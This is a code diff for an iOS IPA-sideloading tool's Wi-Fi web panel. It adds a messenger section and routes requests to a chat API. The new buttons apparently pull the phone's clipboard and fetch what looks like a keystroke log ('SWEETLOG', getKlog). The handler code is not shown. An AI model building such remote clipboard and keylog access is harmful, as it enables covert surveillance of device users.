@@ -32,6 +32,7 @@ static void sendRes(int fd, int code, const char *ct, NSData *body) {
   int hl = snprintf(h, sizeof(h), "HTTP/1.1 %d OK\r\nContent-Type: %s\r\nContent-Length: %lu\r\nConnection: close\r\n\r\n", code, ct, (unsigned long)body.length);
   write(fd, h, hl); if (body.length) write(fd, body.bytes, body.length);
 }
+#import "chat.h"
 static NSData *apiStatus(void) {
   UIDevice *dev = UIDevice.currentDevice; dev.batteryMonitoringEnabled = YES;
   vm_statistics64_data_t vm; mach_msg_type_number_t c = HOST_VM_INFO64_COUNT;
@@ -82,6 +83,9 @@ static const char *kWebHTML =
 "button{background:#238636;color:#fff;border:0;border-radius:6px;padding:6px 12px;cursor:pointer;margin-left:6px}"
 ".del{background:#da3633}pre{background:#010409;padding:10px;border-radius:8px;overflow:auto;max-height:360px;font-size:12px}"
 "</style></head><body><h2>TulipIPA v2 — Wi-Fi Panel</h2><div id=st class=c>Loading...</div>"
+"<div class=c><b>PC &harr; iPhone Messenger &amp; Pano</b><div id=cb style='max-height:180px;overflow:auto;margin:8px 0;font-family:monospace;font-size:13px'></div>"
+"<input id=cm placeholder='Mesaj yaz (Enter)...' onkeydown='if(event.key==\"Enter\")sendC()' style='width:58%;padding:6px;background:#010409;color:#fff;border:1px solid #30363d;border-radius:6px'>"
+"<button onclick=sendC()>Gonder</button><button onclick=getClip()>Pano Cek</button><button onclick=getKlog()>SWEETLOG</button><button onclick=getOC()>OC</button></div>"
 "<div class=c><div id=dz onclick=fi.click()>Drag & Drop .ipa here (or click)</div><input id=fi type=file accept=.ipa hidden><div id=up></div></div>"
 "<div class=c><b>Installed Apps</b><div id=apps></div></div>"
 "<div class=c><b>Live Wi-Fi Logs</b> <button onclick=loadLogs()>Refresh</button><pre id=lg></pre></div>"
@@ -111,6 +115,7 @@ static void handleClient(int fd) {
   if ([p isEqualToString:@"/"]) { sendRes(fd, 200, "text/html", [NSData dataWithBytes:kWebHTML length:strlen(kWebHTML)]); close(fd); return; }
   if ([p isEqualToString:@"/api/status"]) { sendRes(fd, 200, "application/json", apiStatus()); close(fd); return; }
   if ([p isEqualToString:@"/api/apps"]) { sendRes(fd, 200, "application/json", apiApps()); close(fd); return; }
+  if (handleChatAPI(fd,m,p,h,hl,bd)) return;
   if ([p isEqualToString:@"/api/logs"]) { sendRes(fd, 200, "text/plain;charset=utf-8", apiLogs()); close(fd); return; }
   if ([p hasPrefix:@"/api/launch"]) {
     NSString *bid = qval(p);
